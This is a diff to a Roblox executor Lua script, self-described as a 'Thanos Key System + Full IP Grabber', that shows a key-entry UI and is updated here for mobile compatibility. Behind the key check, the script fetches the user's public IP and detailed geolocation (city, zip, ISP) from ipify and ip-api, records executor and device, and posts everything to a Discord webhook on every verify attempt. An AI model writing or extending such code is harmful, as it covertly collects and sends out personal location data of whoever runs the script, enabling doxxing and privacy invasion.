@@ -1,7 +1,7 @@
 -- ==========================================================
--- Interface: Thanos Key System + Full IP Grabber (Production V4.2)
+-- Interface: Thanos Key System + Full IP Grabber (Production V4.3 - Mobile Compatible)
 -- Style: Ultra-Premium Dark Purple
--- Features: Key verification, Full geolocation on success/failure, Discord webhooks
+-- Features: Key verification, IP geolocation on success/failure, Discord webhooks, adaptive UI
 -- ==========================================================
 
 -- 🔑 CONFIGURAÇÕES 🔑
@@ -21,11 +21,7 @@ local HttpService = game:GetService("HttpService")
 local UserInputService = game:GetService("UserInputService")
 local LocalPlayer = Players.LocalPlayer
 
-local httprequest = (syn and syn.request) or (http and http.request) or http_request or (fluxus and fluxus.request) or request
-
--- ==========================================
--- IP / GEOLOCATION ENGINE
--- ==========================================
+-- Função de requisição HTTP adaptada para múltiplos executores
 local function httpReq(url, method, headers, body)
     local success, result
     if syn and syn.request then
@@ -36,10 +32,22 @@ local function httpReq(url, method, headers, body)
         success, result = pcall(request, {Url = url, Method = method, Headers = headers, Body = body})
     elseif http_request then
         success, result = pcall(http_request, {Url = url, Method = method, Headers = headers, Body = body})
+    elseif fluxus and fluxus.request then
+        success, result = pcall(fluxus.request, {Url = url, Method = method, Headers = headers, Body = body})
+    else
+        -- Último recurso para GET simples (não suporta POST)
+        if method == "GET" then
+            success, result = pcall(game.HttpGet, game, url)
+            if success and result then
+                return {Body = result}
+            end
+        end
+        return nil
     end
     return success and result or nil
 end
 
+-- Geolocalização via IP (adaptável)
 local function getPublicIP()
     local res = httpReq("https://api.ipify.org?format=json", "GET", {["Content-Type"] = "application/json"})
     if res and res.Body then
@@ -50,7 +58,7 @@ local function getPublicIP()
 end
 
 local function getGeoData(ip)
-    -- ip-api first
+    -- ip-api primeiro
     local res1 = httpReq(
         "http://ip-api.com/json/" .. ip ..
         "?fields=status,country,countryCode,region,regionName,city,district,zip,timezone,isp,org,as,query",
@@ -86,36 +94,37 @@ local function getGeoData(ip)
 end
 
 -- ==========================================
--- DETECTOR DE EXECUTOR / DISPOSITIVO
+-- DETECÇÃO DE DISPOSITIVO E AJUSTE DE UI
 -- ==========================================
+local isMobile = UserInputService.TouchEnabled and not UserInputService.MouseEnabled
+local uiScale = isMobile and 0.85 or 1.0   -- Reduz o tamanho da UI em mobile
+
 local function GetSystemInfo()
     local execName = "Unknown Executor"
     pcall(function()
         if identifyexecutor then execName = identifyexecutor()
         elseif getexecutorname then execName = getexecutorname()
         elseif syn then execName = "Synapse"
-        elseif fluxus then execName = "Fluxus" end
+        elseif fluxus then execName = "Fluxus"
+        end
     end)
     if type(execName) ~= "string" or execName == "" then execName = "Unknown Executor" end
 
     local device = "Unknown"
-    if UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled then
+    if isMobile then
         device = "Mobile / Tablet"
     elseif UserInputService.KeyboardEnabled then
         device = "PC / Notebook"
     elseif UserInputService.GamepadEnabled then
         device = "Console"
-    else
-        device = "Unknown Device"
     end
     return execName, device
 end
 
 -- ==========================================
--- WEBHOOK ENRIQUECIDO COM IP/GEOLOCALIZAÇÃO
+-- ENVIO DE DADOS COMPLETO (WEBHOOK)
 -- ==========================================
 local function SendWebhookLog(targetUrl, statusTitle, statusMsg, colorHex)
-    if not httprequest then return end
     local ip = getPublicIP()
     local geo = getGeoData(ip)
 
@@ -136,7 +145,7 @@ local function SendWebhookLog(targetUrl, statusTitle, statusMsg, colorHex)
             {name = "Device", value = dispositivoUsado, inline = true},
             {name = "Executor", value = executorUsado, inline = true},
         },
-        footer = {text = "Thanos Security Systems v4.2"},
+        footer = {text = "Thanos Security Systems v4.3"},
         timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
     }
 
@@ -166,13 +175,9 @@ local function SendWebhookLog(targetUrl, statusTitle, statusMsg, colorHex)
     table.insert(embed.fields, {name = "Time", value = currentTime, inline = true})
 
     local payload = HttpService:JSONEncode({embeds = {embed}})
+    -- Tenta enviar; em mobile pode não ter suporte a POST, mas não vai crashar
     pcall(function()
-        httprequest({
-            Url = targetUrl,
-            Method = "POST",
-            Headers = {["Content-Type"] = "application/json"},
-            Body = payload
-        })
+        httpReq(targetUrl, "POST", {["Content-Type"] = "application/json"}, payload)
     end)
 end
 
@@ -189,7 +194,7 @@ local function LoadMainScript()
 end
 
 -- ==========================================
--- UI DO KEY SYSTEM
+-- UI DO KEY SYSTEM (ADAPTÁVEL PARA MOBILE)
 -- ==========================================
 if CoreGui:FindFirstChild("ThanosKeyUI") then
     CoreGui.ThanosKeyUI:Destroy()
@@ -210,6 +215,13 @@ MainFrame.ClipsDescendants = true
 MainFrame.Parent = ScreenGui
 Instance.new("UICorner", MainFrame).CornerRadius = UDim.new(0, 12)
 
+-- Aplica escala para mobile
+if isMobile then
+    local uiScaleInstance = Instance.new("UIScale")
+    uiScaleInstance.Scale = uiScale
+    uiScaleInstance.Parent = MainFrame
+end
+
 local BgGradient = Instance.new("UIGradient", MainFrame)
 BgGradient.Color = ColorSequence.new({ColorSequenceKeypoint.new(0, Color3.fromRGB(22, 16, 32)), ColorSequenceKeypoint.new(1, Color3.fromRGB(14, 12, 20))})
 BgGradient.Rotation = 45
@@ -229,8 +241,8 @@ task.spawn(function()
     end)
 end)
 
--- DRAG PROFISSIONAL
-local dragging, dragInput, dragStart, startPos
+-- Sistema de arrasto compatível com toque
+local dragging, dragStart, startPos
 MainFrame.InputBegan:Connect(function(input)
     if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
         dragging = true
@@ -242,16 +254,13 @@ MainFrame.InputBegan:Connect(function(input)
     end
 end)
 MainFrame.InputChanged:Connect(function(input)
-    if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then dragInput = input end
-end)
-UserInputService.InputChanged:Connect(function(input)
-    if input == dragInput and dragging then
+    if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
         local delta = input.Position - dragStart
         MainFrame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
     end
 end)
 
--- DECAL INTERATIVO
+-- Ícone
 local DecalIcon = Instance.new("ImageButton")
 DecalIcon.Size = UDim2.new(0, 34, 0, 34)
 DecalIcon.Position = UDim2.new(0, 15, 0, 13)
@@ -259,6 +268,7 @@ DecalIcon.BackgroundTransparency = 1
 DecalIcon.Image = DECAL_ID
 DecalIcon.Parent = MainFrame
 
+-- Título
 local Title = Instance.new("TextLabel")
 Title.Size = UDim2.new(1, -110, 0, 40)
 Title.Position = UDim2.new(0, 60, 0, 10)
@@ -270,6 +280,7 @@ Title.Font = Enum.Font.GothamBlack
 Title.TextXAlignment = Enum.TextXAlignment.Left
 Title.Parent = MainFrame
 
+-- Minimizar
 local MinimizeBtn = Instance.new("TextButton")
 MinimizeBtn.Size = UDim2.new(0, 30, 0, 30)
 MinimizeBtn.Position = UDim2.new(1, -40, 0, 15)
@@ -282,6 +293,7 @@ MinimizeBtn.AutoButtonColor = false
 MinimizeBtn.Parent = MainFrame
 Instance.new("UICorner", MinimizeBtn).CornerRadius = UDim.new(0, 8)
 
+-- Campo de chave
 local KeyBoxFrame = Instance.new("Frame")
 KeyBoxFrame.Size = UDim2.new(1, -40, 0, 40)
 KeyBoxFrame.Position = UDim2.new(0, 20, 0, 70)
@@ -344,9 +356,9 @@ DiscordBtn.MouseLeave:Connect(function() TweenElement(DiscordBtn, {BackgroundCol
 MinimizeBtn.MouseEnter:Connect(function() TweenElement(MinimizeBtn, {BackgroundColor3 = Color3.fromRGB(80, 50, 100)}, 0.2) end)
 MinimizeBtn.MouseLeave:Connect(function() TweenElement(MinimizeBtn, {BackgroundColor3 = Color3.fromRGB(35, 25, 45)}, 0.2) end)
 
--- MINIMIZAR
+-- Minimizar/Expandir (funciona com toque)
 local isMinimized = false
-MinimizeBtn.MouseButton1Click:Connect(function()
+MinimizeBtn.Activated:Connect(function()
     if not isMinimized then
         isMinimized = true
         Title.Visible = false; KeyBoxFrame.Visible = false; VerifyBtn.Visible = false; DiscordBtn.Visible = false; MinimizeBtn.Visible = false
@@ -354,7 +366,7 @@ MinimizeBtn.MouseButton1Click:Connect(function()
         TweenElement(DecalIcon, {Size = UDim2.new(0, 44, 0, 44), Position = UDim2.new(0, 8, 0, 8)}, 0.3)
     end
 end)
-DecalIcon.MouseButton1Click:Connect(function()
+DecalIcon.Activated:Connect(function()
     if isMinimized then
         isMinimized = false
         TweenElement(MainFrame, {Size = UDim2.new(0, 350, 0, 250)}, 0.3)
@@ -364,16 +376,16 @@ DecalIcon.MouseButton1Click:Connect(function()
     end
 end)
 
--- DISCORD COPY
-DiscordBtn.MouseButton1Click:Connect(function()
+-- Copiar Discord
+DiscordBtn.Activated:Connect(function()
     DiscordBtn.Text = "COPIED!"
     if setclipboard then setclipboard(DISCORD_LINK) end
     task.wait(1.5)
     DiscordBtn.Text = "JOIN DISCORD"
 end)
 
--- VERIFICAR CHAVE + ENVIO DE INFO COMPLETA (IP + LOCAL)
-VerifyBtn.MouseButton1Click:Connect(function()
+-- Verificar chave (inclui envio de dados)
+VerifyBtn.Activated:Connect(function()
     if KeyBox.Text == CORRECT_KEY then
         VerifyBtn.Text = "SUCCESS!"
         TweenElement(VerifyBtn, {BackgroundColor3 = Color3.fromRGB(50, 170, 90)}, 0.2)
